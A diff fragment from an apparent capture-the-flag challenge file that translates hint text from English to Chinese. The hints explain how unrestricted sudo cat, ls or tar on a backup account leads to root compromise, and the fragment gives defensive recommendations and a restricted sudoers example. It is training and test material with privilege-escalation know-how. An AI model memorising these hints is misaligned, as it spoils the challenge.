+      - 影响：直接通向 root shell
+      - 建议：从 sudo 中移除 tar，使用专用备份用户/脚本
 
-      **Defense recommendations:**
-      1. **Never allow unrestricted cat/ls with sudo**
-      2. Use purpose-built backup scripts with minimal privileges
-      3. Implement principle of least privilege
-      4. Encrypt sensitive backups
-      5. Store backups outside main system
-      6. Rotate SSH keys regularly
-      7. Implement MFA for privileged accounts
-      8. Regular sudo configuration audits
-      9. Monitor sudo usage (all commands logged)
-      10. User security training on sudo risks
+      **防御建议：**
+      1. **绝不允许 sudo 下无限制的 cat/ls**
+      2. 使用专职备份脚本，仅授予最小权限
+      3. 实施最小权限原则
+      4. 加密敏感备份
+      5. 将备份存储于主系统之外
+      6. 定期轮换 SSH 密钥
+      7. 为特权账户实施 MFA
+      8. 定期审计 sudo 配置
+      9. 监控 sudo 使用（所有命令均记录）
+      10. 对用户进行 sudo 风险的安全培训
 
-      **Secure backup alternative:**
-      Instead of giving backup user sudo cat, create specific backup script:
+      **安全备份替代方案：**
+      不要给备份用户 sudo cat，而应创建专用备份脚本：
       ```bash
       # /usr/local/bin/backup-script (owned by root, 750)
       #!/bin/bash
@@ -1117,23 +1117,23 @@ hints:
       # Only backs up specific directories, no arbitrary file read
       ```
 
-      **Sudoers entry:**
+      **Sudoers 条目：**
       ```
       backup ALL=(root) NOPASSWD: /usr/local/bin/backup-script
       # Can only run specific backup script, not arbitrary cat
       ```
 
-      **Lessons for security:**
-      - sudo cat = complete information disclosure
-      - Any file read capability exposes entire system
-      - NOPASSWD eliminates protection layer
-      - Backup accounts are high-value targets
-      - Root SSH keys enable multi-system compromise
-      - Database backups contain all sensitive data
-      - sudo monitoring is essential
+      **安全教训：**
+      - sudo cat = 完整信息泄露
+      - 任何文件读取能力都会暴露整个系统
+      - NOPASSWD 消除了保护层
+      - 备份账户是高价值目标
+      - Root SSH 密钥可实现多系统沦陷
+      - 数据库备份包含所有敏感数据
+      - sudo 监控至关重要
 
-      The flag demonstrates that even "read-only" sudo permissions (cat, ls) can lead
-      to complete system compromise through information disclosure and credential theft.
+      Flag 证明，即使是"只读"的 sudo 权限（cat、ls）也能导致
+      完整的系统沦陷——通过信息泄露与凭据窃取。
     unlock_after_minutes: 25
 
 credentials:
